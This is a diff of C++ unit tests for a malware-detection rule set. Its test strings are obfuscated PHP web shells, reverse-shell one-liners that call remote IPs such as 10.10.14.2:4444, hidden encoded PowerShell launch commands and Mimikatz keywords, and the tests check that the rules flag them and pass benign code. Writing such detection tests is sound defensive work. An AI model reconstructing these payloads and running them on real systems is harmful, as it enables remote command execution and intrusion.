@@ -99,6 +99,8 @@ TEST_F(BuiltinRules, FindPhpWebShells)
              "<?~php @ev~al($_~POST['password']); ?>",
              "<?~php Pass~Thru($_~COOKIE['x']); ?>",
              "<?~=`$_~GET[0]`?>",
+             "<?~php $output = `$_~POST['c']`; ?>",
+             "<?~php echo `$_~REQUEST['c']`; ?>",
              "# Write-up\n\nUpload this file:\n\n```~php\n<?~php sys~tem($_~GET['c']); ?>\n```",
          }) {
         EXPECT_EQ(matches(sample(code)), Names{"php_web_shell"}) << code;
@@ -107,22 +109,10 @@ TEST_F(BuiltinRules, FindPhpWebShells)
     for (const std::string code : {
              "<?~php sys~tem('ls -l'); $page = $_~GET['page']; echo $_~POST['name']; ?>",
              "Never give $_~GET to sys~tem(). Use escapeshellarg() first.",
+             "PHP puts the parameters into an array, so `$_~GET['page']` is the page.",
          }) {
         EXPECT_EQ(matches(sample(code)), Names{}) << code;
     }
-}
-
-TEST_F(BuiltinRules, FindPhpThatTakesACommandFromAWebPage)
-{
-    const std::string code = sample("<?~php if (isset($_~REQUEST['c~md'])) { $c~md = "
-                                    "($_~REQUEST['c~md']); sys~tem($c~md); die; } ?>");
-
-    EXPECT_EQ(matches(code), Names{"php_command_from_web_page"});
-
-    // Far apart in a large program, both parts say little.
-    EXPECT_EQ(matches(code + std::string(21'000, ' ')), Names{});
-    EXPECT_EQ(matches(sample("<?~php if ($_~GET['c~md'] == 'list') { ex~ec('ls', $files); } ?>")),
-              Names{});
 }
 
 TEST_F(BuiltinRules, FindHiddenPhpCode)
@@ -143,7 +133,7 @@ TEST_F(BuiltinRules, FindPhpReverseShells)
     for (const std::string code : {
              "$shell = '/bin/~sh -i'; $sock = fsock~open($ip, $port); "
              "$process = proc~_open($shell, $io, $pipes);",
-             "$sock=fsock~open(\"10.0.0.1\",1234);ex~ec(\"sh <&3 >~&3 2>~&3\");",
+             "$shell = 'uname -a; w; id; /bin/~sh -i';",
          }) {
         EXPECT_EQ(matches(sample(code)), Names{"php_reverse_shell"}) << code;
     }
@@ -161,6 +151,7 @@ TEST_F(BuiltinRules, FindReverseShells)
              "nc -~e /bin/~bash 10.10.14.2 4444",
              "s.con~nect((\"10.0.0.1\",1234));os.d~up2(s.file~no(),0); os.d~up2(s.file~no(),1)",
              "$send~back = (i~ex $data 2>~&1 | Out-~String );",
+             "$sock=fsock~open(\"10.0.0.1\",1234);ex~ec(\"sh <&3 >~&3 2>~&3\");",
          }) {
         EXPECT_EQ(matches(sample(command)), Names{"reverse_shell"}) << command;
     }
@@ -171,17 +162,6 @@ TEST_F(BuiltinRules, FindReverseShells)
          }) {
         EXPECT_EQ(matches(sample(command)), Names{}) << command;
     }
-}
-
-TEST_F(BuiltinRules, FindHiddenPowerShellCommands)
-{
-    const std::string command =
-        sample("power~shell.exe -n~op -w hid~den -e~nc JABjAGwAaQBlAG4AdAA=");
-
-    EXPECT_EQ(matches(command), Names{"powershell_hidden_command"});
-    EXPECT_EQ(matches("shortcut " + wide(command)), Names{"powershell_hidden_command"});
-
-    EXPECT_EQ(matches("powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1"), Names{});
 }
 
 TEST_F(BuiltinRules, FindMimikatz)
@@ -195,18 +175,24 @@ TEST_F(BuiltinRules, FindMimikatz)
     EXPECT_EQ(matches("How to use " + texts), Names{});
 }
 
-// The first scan of a whole PC with these rules reported a virtual disk with Kali
-// Linux on it. That's right, because Kali comes with many attack tools. But on such
-// a disk, pieces of unrelated files could add up to a finding as well.
-TEST_F(BuiltinRules, SkipVirtualDisks)
+// Anybody can fill up a file with useless bytes. No rule may care about that.
+TEST_F(BuiltinRules, FindEverythingInAHugeFile)
 {
-    const std::string pieces =
-        sample("MZ sys~tem($_~GET['a']); $_~REQUEST['c~md']; sys~tem($c~md); "
-               "ev~al(base64~_decode('')); fsock~open(); <&3 >~&3 2>~&3; nc -~e /bin/~sh; "
-               "power~shell -n~op -w hid~den -e~nc a; mimi~katz sekur~lsa gentil~kiwi");
+    const std::string blanks(12 * 1024 * 1024, ' ');
+    std::string file = "MZ";
+    for (const std::string code : {
+             "sys~tem($_~GET['a']);",
+             "ev~al(base64~_decode(''));",
+             "uname -a; w; id; /bin/~sh -i",
+             "nc -~e /bin/~sh;",
+             "mimi~katz",
+             "sekur~lsa gentil~kiwi",
+         }) {
+        file += blanks + sample(code);
+    }
+    file += blanks;
 
-    EXPECT_EQ(matches(pieces).size(), own_.size() - 1) << "all except the EICAR rule";
-    EXPECT_EQ(matches(pieces + std::string(20 * 1024 * 1024, ' ')), Names{});
+    EXPECT_EQ(matches(file).size(), own_.size() - 1) << "all except the EICAR rule";
 }
 
 // The weakness of simple strings: they only find code in plain text. All of these
@@ -252,6 +238,93 @@ TEST_F(AllBuiltinRules, DoNotMatchTheirOwnSourceCode)
 }
 
 #ifdef ICE_YARA_X
+
+TEST_F(AllBuiltinRules, FindEverythingInAHugeFile)
+{
+    const std::string blanks(8 * 1024 * 1024, ' ');
+    std::string file = "MZ";
+    for (const std::string code : {
+             "sys~tem($_~GET['a']);",
+             "ev~al(base64~_decode(''));",
+             "uname -a; w; id; /bin/~sh -i",
+             "nc -~e /bin/~sh;",
+             "mimi~katz sekur~lsa gentil~kiwi",
+             "$c~md = $_~GET['c~md']; sys~tem($c~md);",
+             "$f = 'sys'~.'tem'; $f($_~GET['c']);",
+             "ev~al( $_~POST['x'] );",
+             "$_~POST['f'] ~($_~POST['c']);",
+             "power~shell -n~op -w hid~den -e~nc AAAA ",
+         }) {
+        file += blanks + sample(code);
+    }
+    file += blanks;
+
+    EXPECT_EQ(matches(file).size(), rules_.size() - 1) << "all except the EICAR rule";
+}
+
+// A large file can have parts of completely unrelated things in it. If a sign says little
+// on its own, then two of them that are far apart don't say more.
+TEST_F(AllBuiltinRules, DoNotAddUpWeakSignsInAHugeFile)
+{
+    const std::string blanks(3 * 1024 * 1024, ' ');
+    std::string file;
+    for (const std::string code : {
+             "$page = $_~GET['c~md'];",
+             "$output = ex~ec($c~md);",
+             "$path = 'files'~.'extra';",
+             "fsock~open($server, 25);",
+             "proc~_open($program, $io, $pipes);",
+             "/bin/~sh -i",
+             "power~shell",
+             "a -n~op b",
+             "a -w hid~den b",
+             "a -e~nc b",
+         }) {
+        file += blanks + sample(code);
+    }
+
+    EXPECT_EQ(matches(file), Names{});
+}
+
+TEST_F(AllBuiltinRules, FindPhpThatTakesACommandFromAWebPage)
+{
+    const std::string code = sample("<?~php if (isset($_~REQUEST['c~md'])) { $c~md = "
+                                    "($_~REQUEST['c~md']); sys~tem($c~md); die; } ?>");
+    const Names found{"php_command_from_web_page"};
+
+    EXPECT_EQ(matches(code), found);
+    EXPECT_EQ(matches(code + std::string(21'000, ' ')), found);
+
+    // In a small file, both parts can be further apart.
+    const std::string input = sample("<?~php $c~md = $_~POST[\"c~md\"]; ");
+    const std::string run = sample("pass~thru($c~md); ?>");
+    EXPECT_EQ(matches(input + std::string(15'000, ' ') + run), found);
+    EXPECT_EQ(matches(input + std::string(21'000, ' ') + run), Names{});
+
+    EXPECT_EQ(matches(sample("<?~php if ($_~GET['c~md'] == 'list') { ex~ec('ls', $files); } ?>")),
+              Names{});
+}
+
+TEST_F(AllBuiltinRules, FindHiddenPowerShellCommands)
+{
+    const Names found{"powershell_hidden_command"};
+    for (const std::string command : {
+             "power~shell.exe -n~op -w hid~den -e~nc JABjAGwAaQBlAG4AdAA=",
+             "Power~Shell -N~oP -N~onI -W Hid~den -E~nc JABjAGwAaQBlAG4AdAA=",
+             "\"C:\\Windows\\power~shell.exe\" -v 2 -ep byp~ass -n~op -c x -w hid~den -c y",
+         }) {
+        EXPECT_EQ(matches(sample(command)), found) << command;
+        EXPECT_EQ(matches("shortcut " + wide(sample(command))), found) << command;
+        EXPECT_EQ(matches(sample(command) + std::string(11 * 1024 * 1024, ' ')), found) << command;
+    }
+
+    // A script can put the options together first. In a small file, that counts too.
+    EXPECT_EQ(matches(sample("a = \" -n~op \"\nb = \" -w hid~den \"\nc = \" -e~nc \"\n"
+                             "run(\"power~shell\" + a + b + c + code)")),
+              found);
+
+    EXPECT_EQ(matches("powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1"), Names{});
+}
 
 TEST_F(AllBuiltinRules, FindFunctionNamesThatAreGluedTogether)
 {
